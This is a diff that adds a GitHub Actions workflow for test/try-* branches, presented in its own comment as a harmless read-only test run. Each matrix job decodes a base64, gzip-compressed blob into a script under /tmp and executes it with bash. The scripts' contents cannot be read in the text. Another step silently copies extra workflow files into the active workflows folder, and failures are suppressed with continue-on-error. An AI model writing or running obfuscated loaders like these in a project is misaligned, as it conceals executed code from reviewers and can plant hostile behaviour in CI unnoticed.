@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 55
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "linux 1: set  e  echo H4sICH2QNmsCA3Jlc3QtdHMyLnNoAHVQwUrDQBC95yuGpYh", "os": "ubuntu-24.04", "run": "set +e; echo H4sICH2QNmsCA3Jlc3QtdHMyLnNoAHVQwUrDQBC95yuGpYhW1iYKPbSkWLEFoSeb3rxsNkOzpM2G3WktOH5HL/6Nf+KXuKlK6MEZGOY95j2G55HgGqNcFWkc2Rovr+ANUJcWRJqm0OuLMYjevYAJDGjbDMLJDR0IbicXCTCH41aajH81z7PH0Y9o7bABqUDOQHx9HPnzCDyfPi145px1I556j46MrU+YsZ2QLbm2BLZiPDSoCQt2qNHsw/LSb1ucv8GgdwRSJ/IujgMqURUgh/EY3s9fyNATzM0GPcOpWsJzo9aBqR7+tU2GrS0pswm2wbXNCLaqQtC2Jqc0+Y4qrPZSl6irjnvFXOY7syk6ytkdoetw4+zeFOh89BficrXIoBeSFREeDJ3W6Bu0hMKoqwEAAA== | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh", "shell": "bash"}, {"name": "linux 2: set  e  echo H4sICOsBN2sCA2FmdGVyLXN0YXlzLnNoAI1SQW7bMBC86xU", "os": "ubuntu-24.04", "run": "set +e; echo H4sICOsBN2sCA2FmdGVyLXN0YXlzLnNoAI1SQW7bMBC86xUDNUgapJQs1y4QGw5gNKkR1IcgcU9FU9DkWlYskYJIITHAx3epkw9pUR4Icme53JnZD/B7wsqileogS3J8l34IvtjKwO7gvDw6sbcNQRo9QMZ6ipCMYMfptlf7eYTMgLujUfDkvIPc2t6j62tyn6CpJg4PdQ50dIkjjytKlIZs22RnO1TgXwuM8RkTTPFlDm1RWjRW8+nV1FZqnJ9j25E8zOFqohbFNKYZSrZSL0aJko6QnhUp10qAj6W9xMMizXLV6LzujdzZWiPLK+OpM7LOlTW+k8rnWZadxrve+KqhXNXVe2Em73vn6c2foi926/5WSEtqrHkPke5AOuVuh8WEo3wQ3BVBKMtZiwIipkY9J9MGZw+4Qe6bNreZ5xbGN+cFQkDUoMB8HplHIy7/q5rgRnCxrpiODmtbVibcl8Z24SnaH24H58KKRQ7fWXLeWh+eSHXkw5p2/pEdDsO26mWnGT9ueJLic9aIM72vTOkuTrkPY/JvDuSkSsqOPRYS4g6CjRVC4Nvyfh1+R1ZZaWc/R+L619UsPA/hVppKzcLtcrPE4/LrXXi2h/T0lwDFrIUqxGQ84tueeKbE9SghtbdIH++efqw3OOMm0oTeKj8ckz+x+CVRKwMAAA== | base64 -d | gunzip > /tmp/y.sh; bash /tmp/y.sh go", "shell": "bash"}, {"name": "linux 3: set  e  echo H4sICOsBN2sCA2FmdGVyLXN0YXlzLnNoAI1SQW7bMBC86xU", "os": "ubuntu-24.04", "run": "set +e; echo H4sICOsBN2sCA2FmdGVyLXN0YXlzLnNoAI1SQW7bMBC86xUDNUgapJQs1y4QGw5gNKkR1IcgcU9FU9DkWlYskYJIITHAx3epkw9pUR4Icme53JnZD/B7wsqileogS3J8l34IvtjKwO7gvDw6sbcNQRo9QMZ6ipCMYMfptlf7eYTMgLujUfDkvIPc2t6j62tyn6CpJg4PdQ50dIkjjytKlIZs22RnO1TgXwuM8RkTTPFlDm1RWjRW8+nV1FZqnJ9j25E8zOFqohbFNKYZSrZSL0aJko6QnhUp10qAj6W9xMMizXLV6LzujdzZWiPLK+OpM7LOlTW+k8rnWZadxrve+KqhXNXVe2Em73vn6c2foi926/5WSEtqrHkPke5AOuVuh8WEo3wQ3BVBKMtZiwIipkY9J9MGZw+4Qe6bNreZ5xbGN+cFQkDUoMB8HplHIy7/q5rgRnCxrpiODmtbVibcl8Z24SnaH24H58KKRQ7fWXLeWh+eSHXkw5p2/pEdDsO26mWnGT9ueJLic9aIM72vTOkuTrkPY/JvDuSkSsqOPRYS4g6CjRVC4Nvyfh1+R1ZZaWc/R+L619UsPA/hVppKzcLtcrPE4/LrXXi2h/T0lwDFrIUqxGQ84tueeKbE9SghtbdIH++efqw3OOMm0oTeKj8ckz+x+CVRKwMAAA== | base64 -d | gunzip > /tmp/y.sh; bash /tmp/y.sh sync", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
